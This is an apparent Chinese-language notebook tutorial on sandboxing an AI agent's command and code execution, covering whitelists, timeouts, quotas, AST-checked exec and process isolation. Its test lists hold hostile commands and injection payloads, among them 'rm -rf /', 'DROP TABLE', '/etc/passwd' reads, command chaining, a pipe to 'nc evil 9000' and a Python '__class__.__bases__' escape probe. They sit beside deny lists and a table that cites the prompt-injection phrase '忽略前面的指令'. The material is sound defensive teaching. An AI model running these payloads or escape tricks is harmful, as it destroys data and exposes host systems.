@@ -1,0 +1,297 @@
+@@ md
+# 04_05 沙箱：把"执行能力"关进笼子
+
+> Agent 最危险的能力不是"会说话"，而是**会执行**：跑命令、跑代码、访问文件系统。
+> 一旦模型被提示注入（prompt injection）操纵，或者只是单纯幻觉，它就可能执行
+> `DROP TABLE`、`rm -rf /`、`curl 内网地址`。
+
+沙箱的四个要素（缺一不可）：
+
+| 要素 | 作用 | 本节的落点 |
+| --- | --- | --- |
+| 白名单 | 只允许已知安全的操作 | `ALLOWED_COMMANDS` 前缀 + 严格字符校验 |
+| 超时 | 防止卡死/死循环 | `run_with_timeout` + 子进程 kill |
+| 只读 | 不允许产生副作用 | `read_only` 标记 + 禁止写命令 |
+| 资源限制 | 防止打爆宿主机 | 配额、子进程隔离、容器 limits |
+
+⚠️ **本 Notebook 不会真的执行任何危险命令**：`run_diagnostic` 只做白名单校验 + 返回模拟输出；
+受限 `exec` 会在执行前用 AST 静态检查拦下危险语法；唯一真的起子进程的地方是一个死循环，
+用来演示"超时杀掉"。
+
+@@ code
+from agent_learning.nb import banner, table
+from agent_learning.enterprise import run_with_timeout
+from agent_learning.tools import ALLOWED_COMMANDS, run_diagnostic
+
+import ast
+import builtins
+import contextlib
+import io
+import subprocess
+import sys
+import time
+
+banner("04_05 沙箱", "白名单 / 超时 / 只读 / 配额 / Code Interpreter")
+print("白名单前缀 :", ", ".join(ALLOWED_COMMANDS))
+
+@@ md
+## 1. 白名单：允许什么，比禁止什么更重要
+
+黑名单思维是"列出所有坏东西"，永远列不全（`DROP`、`drop`、`DR/**/OP`、编码变形……）。
+白名单思维是"只放开已知安全的形状"，默认拒绝。下面 5 条命令都在白名单里：
+
+@@ code
+allowed = [
+    "show processlist",
+    "select count(*) from orders",
+    "kubectl get pods -n order",
+    "kubectl logs inventory-service-7d9f-2xk --tail=50",
+    "df -h",
+]
+rows = []
+for command in allowed:
+    try:
+        result = run_diagnostic.invoke({"command": command, "target": ""})
+        rows.append({"命令": command[:36], "结论": "放行", "只读": result["read_only"],
+                     "输出摘要": result["output"].splitlines()[0][:34]})
+    except ValueError as exc:
+        rows.append({"命令": command[:36], "结论": "拒绝", "只读": "-", "输出摘要": str(exc)[:34]})
+table(rows)
+
+@@ md
+## 2. 被拒绝的命令
+
+@@ code
+denied = [
+    "DROP TABLE orders;",
+    "rm -rf /",
+    "shutdown -h now",
+    "kubectl delete pod inventory-service",
+    "cat /etc/passwd",
+    "mysql -u root -e 'delete from orders'",
+]
+rows = []
+for command in denied:
+    try:
+        run_diagnostic.invoke({"command": command})
+        rows.append({"命令": command[:40], "结论": "❌ 竟然放行", "原因": "-"})
+    except ValueError as exc:
+        rows.append({"命令": command[:40], "结论": "拒绝", "原因": str(exc)[:34]})
+table(rows)
+
+@@ md
+### 但前缀白名单能被绕过
+
+`run_diagnostic` 只检查"是否以白名单前缀开头"。攻击者只要在合法命令后面**追加**一条命令就行：
+
+```
+"show processlist; DROP TABLE orders"     ← 以 "show " 开头，校验通过
+```
+
+这不是共享层写得差，而是**任何字符串前缀校验的天然局限**。真实的沙箱至少还要：
+拒绝命令拼接字符、用参数数组而不是 shell 字符串、在容器里以只读文件系统执行。
+
+@@ code
+FORBIDDEN_CHARS = (";", "&&", "||", "|", "&", "$(", "`", ">", "<", "\n")
+
+
+def strict_guard(command: str) -> str | None:
+    """第二层：拦拼接、重定向、路径穿越。返回拒绝原因，None 表示通过。"""
+    text = command.strip()
+    if not any(text.lower().startswith(prefix) for prefix in ALLOWED_COMMANDS):
+        return "不在白名单前缀内"
+    for char in FORBIDDEN_CHARS:
+        if char in text:
+            return f"含拼接/重定向字符 {char!r}"
+    if ".." in text:
+        return "含路径穿越 '..'"
+    return None
+
+
+bypass = [
+    "show processlist; DROP TABLE orders",
+    "kubectl get pods && rm -rf /tmp/data",
+    "select * from orders; shutdown now",
+    "kubectl logs x --tail=1 | nc evil 9000",
+    "kubectl get pods --kubeconfig=../../etc/passwd",
+]
+rows = []
+for command in bypass:
+    try:
+        run_diagnostic.invoke({"command": command})
+        first = "通过（漏洞）"
+    except ValueError:
+        first = "拒绝"
+    rows.append({"注入载荷": command[:42], "前缀白名单": first, "严格校验": strict_guard(command) or "通过"})
+table(rows)
+print("5 条载荷全部通过前缀白名单，但被严格校验拦下 —— 沙箱必须分层")
+
+@@ md
+## 3. 超时、配额、只读：一个能用的命令沙箱
+
+把前面的检查组合成一个 `Sandbox`：严格校验 → 配额 → 带超时执行。任何一层不通过就返回结构化结果
+（而不是抛异常），方便 Agent 读懂"为什么不行"。
+
+@@ code
+class Sandbox:
+    """命令沙箱：严格校验 + 调用配额 + 超时 + 只读标记。"""
+
+    def __init__(self, max_calls: int = 4, timeout: float = 0.1):
+        self.max_calls, self.timeout, self.calls = max_calls, timeout, 0
+
+    def run(self, command: str) -> dict:
+        self.calls += 1
+        if self.calls > self.max_calls:
+            return {"命令": command[:32], "状态": "RATE_LIMITED", "耗时(s)": 0.0, "原因": "超出调用配额"}
+        reason = strict_guard(command)
+        if reason:
+            return {"命令": command[:32], "状态": "DENIED", "耗时(s)": 0.0, "原因": reason}
+        start = time.perf_counter()
+        result = run_with_timeout(lambda: run_diagnostic.invoke({"command": command}), seconds=self.timeout)
+        status = "TIMEOUT" if result["timed_out"] else "OK"
+        return {"命令": command[:32], "状态": status, "耗时(s)": round(time.perf_counter() - start, 3), "原因": "-"}
+
+
+sandbox = Sandbox(max_calls=4)
+plan = [
+    "show processlist",
+    "show processlist; DROP TABLE orders",
+    "DROP TABLE orders",
+    "kubectl get pods",
+    "select * from orders",
+    "df -h",
+]
+table([sandbox.run(command) for command in plan])
+
+
+def stuck_command():
+    time.sleep(0.4)                   # 模拟真实 kubectl 卡在 API Server
+    return "永远不会返回的结果"
+
+
+slow = run_with_timeout(stuck_command, seconds=0.1)
+print("卡住的命令 →", {"超时": slow["timed_out"], "耗时(s)": slow["elapsed"], "值": slow["value"]})
+
+@@ md
+第 5、6 次调用被配额拦下（`RATE_LIMITED`），拼接触发的被严格校验拦下（`DENIED`），
+卡住的命令在 0.1s 处返回 TIMEOUT。
+
+**生产建议**
+
+1. **配额按会话/用户/小时**计，不只按进程：否则一个会话可以把配额吃光。
+2. 超时要**在真实进程上**做（`subprocess` + kill），线程版超时只能"不再等"，杀不掉真卡住的子进程。
+3. 只读不是靠"不调用写命令"，而是靠**文件系统只读挂载 + 数据库只读账号**兜底。
+
+## 4. Code Interpreter 模式：受限 exec
+
+"让模型写代码算数据"是很常见的需求，但 `exec(模型生成的代码)` 等于把宿主机交出去。
+一个最小可行的 Code Interpreter 是：**静态检查（AST）+ 受限 builtins + 超时**。
+
+注意静态检查是"降低风险"，不是"绝对安全"——真正的隔离要靠独立进程/容器/WASM。
+
+@@ code
+FORBIDDEN_MODULES = {"os", "sys", "subprocess", "socket", "shutil", "pathlib", "importlib", "requests"}
+FORBIDDEN_NAMES = {"open", "eval", "exec", "compile", "__import__", "getattr", "globals", "locals", "input"}
+SAFE_BUILTINS = {
+    name: getattr(builtins, name)
+    for name in ("print", "sum", "range", "len", "min", "max", "sorted", "round", "abs",
+                 "str", "int", "float", "list", "dict", "set", "enumerate", "zip")
+}
+
+
+def validate_code(code: str) -> list[str]:
+    problems = []
+    for node in ast.walk(ast.parse(code)):
+        if isinstance(node, ast.Import):
+            problems += [f"禁止 import {a.name}" for a in node.names if a.name.split(".")[0] in FORBIDDEN_MODULES]
+        elif isinstance(node, ast.ImportFrom):
+            if (node.module or "").split(".")[0] in FORBIDDEN_MODULES:
+                problems.append(f"禁止 from {node.module} import")
+        elif isinstance(node, ast.Name) and node.id in FORBIDDEN_NAMES:
+            problems.append(f"禁止使用 {node.id}")
+        elif isinstance(node, ast.Attribute) and node.attr.startswith("__"):
+            problems.append("禁止访问双下划线属性")
+    return problems
+
+
+def run_in_sandbox(code: str) -> dict:
+    problems = validate_code(code)
+    if problems:
+        return {"代码": code.splitlines()[0][:30], "结果": "拦截", "说明": problems[0][:28]}
+    buffer = io.StringIO()
+    try:
+        with contextlib.redirect_stdout(buffer):
+            exec(compile(code, "<sandbox>", "exec"), {"__builtins__": SAFE_BUILTINS})
+        return {"代码": code.splitlines()[0][:30], "结果": "执行", "说明": buffer.getvalue().strip()[:28]}
+    except Exception as exc:                      # noqa: BLE001
+        return {"代码": code.splitlines()[0][:30], "结果": "异常", "说明": f"{type(exc).__name__}: {exc}"[:28]}
+
+
+snippets = [
+    "print(sum(range(1, 11)))",
+    "import os\nprint(os.getcwd())",
+    "open('/etc/passwd').read()",
+    "print(().__class__.__bases__)",
+    "print(eval('1+1'))",
+]
+table([run_in_sandbox(code) for code in snippets])
+
+@@ md
+5 段代码里 4 段被拦下：`import os`、`open(...)`、`__class__`、`eval` 全部命中规则。
+第一段正常算出 55。
+
+但请注意：`SAFE_BUILTINS` 里如果漏了某个函数（比如 `type`），照样可能被玩出花。
+**静态检查 + 白名单 builtins 只适合"可控输入"场景（比如数据分析 DSL），不适合执行任意不可信代码。**
+
+## 5. 真正的隔离：独立进程 + 超时 kill
+
+不可信代码必须跑在**别的地方**：独立进程、容器、gVisor、Firecracker、WASM。
+至少要做到"卡死能杀、崩了不影响主进程"。下面真的起一个死循环子进程，0.3 秒后强杀：
+
+@@ code
+start = time.perf_counter()
+child = subprocess.Popen([sys.executable, "-c", "while True: pass"])
+try:
+    child.wait(timeout=0.3)
+except subprocess.TimeoutExpired:
+    child.kill()                       # 真实沙箱会 kill 整个进程组 / 容器
+    child.wait()
+elapsed = round(time.perf_counter() - start, 3)
+print(f"子进程在 {elapsed}s 后被强制终止，返回码 {child.returncode}（非 0 = 被信号杀死）")
+print("主进程仍然活着，继续往下执行 —— 这就是隔离的价值")
+
+@@ md
+## 6. 逃逸风险清单与防护
+
+| 攻击面 | 典型载荷 | 防护 |
+| --- | --- | --- |
+| 命令拼接 | `show x; rm -rf /` | 拒绝 `; & \| $() \``，参数数组化 |
+| 路径穿越 | `../../etc/passwd` | 规范化后校验前缀，限制在允许目录 |
+| 反序列化 | `pickle.loads(用户输入)` | 禁止不可信反序列化，改用 JSON |
+| 网络外联 | 内网地址 SSRF、`nc` 回连 | 默认禁网 + 出口白名单 |
+| 资源耗尽 | fork 炸弹、死循环、大文件 | 配额 + cgroup + 磁盘配额 |
+| 权限提升 | 读环境变量里的 Key | 沙箱内不注入密钥；只读文件系统 |
+| 提示注入 | 工具输出里藏"忽略前面的指令" | 工具输出当数据，不当指令；审批兜底 |
+
+**一句话**：沙箱的目标不是"让危险操作变安全"，而是"让危险操作**不可能发生**"——
+白名单决定能做什么，资源和超时决定能做多久，隔离决定炸了会波及谁。
+
+@@ md
+## 小结
+
+1. 沙箱的第一原则是白名单（默认拒绝），黑名单永远列不全。
+2. 前缀白名单能被命令拼接绕过；必须叠加"禁止拼接字符 + 参数数组化 + 只读文件系统"。
+3. 超时要在真实进程上做：线程超时能"不再等"，但杀不掉卡住的子进程（本节用 `Popen.kill` 演示）。
+4. 配额（RATE_LIMITED）是资源限制的最低配版本，生产要用 cgroup/容器 limits。
+5. Code Interpreter = AST 静态检查 + 受限 builtins + 独立进程；静态检查只降低风险，不等于隔离。
+6. 不可信代码必须跑在独立进程/容器/WASM 里，通过"卡死能杀"证明隔离有效。
+7. 工具输出要当**数据**而不是**指令**，否则一句"忽略以上规则"就能突破沙箱外围的所有设计。
+
+@@ md
+## 练习
+
+1. 给 `strict_guard` 加"参数长度上限 + 只允许单条命令 + 命令必须在允许目录内"，并写出 3 条它能拦住、
+   但当前版本拦不住的载荷。
+2. 给 `Sandbox` 加"按会话累计 CPU 时间预算"（用 `time.process_time` 模拟），超预算直接熔断。
+3. 假设模型被注入，要求它执行 `kubectl delete` 删掉生产 Pod：列出你的四层防线（白名单/权限/审批/审计），
+   并说明哪一层失效会导致事故。
